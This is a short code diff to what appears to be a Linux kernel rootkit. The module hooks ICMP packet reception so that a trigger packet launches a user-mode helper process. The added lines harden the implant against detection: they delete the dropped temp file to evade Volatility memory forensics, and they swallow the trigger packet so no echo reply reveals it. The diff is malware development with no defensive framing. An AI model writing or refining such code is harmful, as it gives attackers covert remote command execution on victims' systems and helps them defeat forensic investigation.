@@ -279,8 +279,8 @@ notrace static void nch_netpkt_process(void)
         call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
         nch_unlink_file(tmp_path);
 #else
-        /* UMH_WAIT_EXEC: block until exec starts; safe on system_wq (no kmod_wq deadlock). */
         call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
+        nch_unlink_file(tmp_path); /* F20: unlink on >=4.17; prevents Volatility tmpfs walk */
 #endif
     }
 }
@@ -365,6 +365,9 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
                         if (rw) { INIT_WORK(&rw->work, nch_netpkt_wq); schedule_work(&rw->work); }
                         else atomic_set(&trigger_inflight, 0);
                     }
+                    /* F19: consume trigger pkt — prevents kernel echo reply leaking ID */
+                    kfree_skb(skb);
+                    return NET_RX_DROP;
                 }
             }
         }
